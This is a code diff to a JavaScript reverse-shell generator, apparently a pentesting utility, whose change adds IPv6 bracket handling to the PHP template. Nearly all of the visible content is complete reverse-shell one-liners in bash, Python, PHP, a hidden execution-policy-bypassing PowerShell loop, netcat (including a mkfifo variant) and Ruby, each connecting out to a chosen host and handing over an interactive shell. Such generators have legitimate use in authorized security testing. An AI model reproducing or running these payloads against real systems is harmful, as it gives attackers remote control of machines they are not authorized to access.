@@ -58,7 +58,7 @@ export function initRevshellTool() {
   const rsTemplates = {
     bash: (ip, p) => `${ipv6Note(ip)}bash -i >& /dev/tcp/${ip}/${p} 0>&1`,
     python: (ip, p) => `python3 -c 'import socket,subprocess,os;s=socket.create_connection(("${ip}",${p}));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(["/bin/sh","-i"])'`,
-    php: (ip, p) => `php -r '$sock=fsockopen("${ip}",${p});$proc=proc_open("/bin/sh -i", array(0=>$sock, 1=>$sock, 2=>$sock), $pipes);'`,
+    php: (ip, p) => `php -r '$sock=fsockopen("${isIpv6Target(ip) ? `[${ip}]` : ip}",${p});$proc=proc_open("/bin/sh -i", array(0=>$sock, 1=>$sock, 2=>$sock), $pipes);'`,
     powershell: (ip, p) => `powershell -NoP -NonI -W Hidden -Exec Bypass -Command "$client = New-Object System.Net.Sockets.TCPClient('${ip}',${p});$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"`,
     netcat: (ip, p) => isIpv6Target(ip) ? `nc -6 -e /bin/sh ${ip} ${p}\n# Alt (no -e): rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc -6 ${ip} ${p} >/tmp/f` : `nc -e /bin/sh ${ip} ${p}\n# Alt (no -e): rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc ${ip} ${p} >/tmp/f`,
     ruby: (ip, p) => `ruby -rsocket -e 'exit if fork;c=TCPSocket.new("${ip}","${p}");while(cmd=c.gets);IO.popen(cmd,"r"){|io|c.print io.read} end'`,
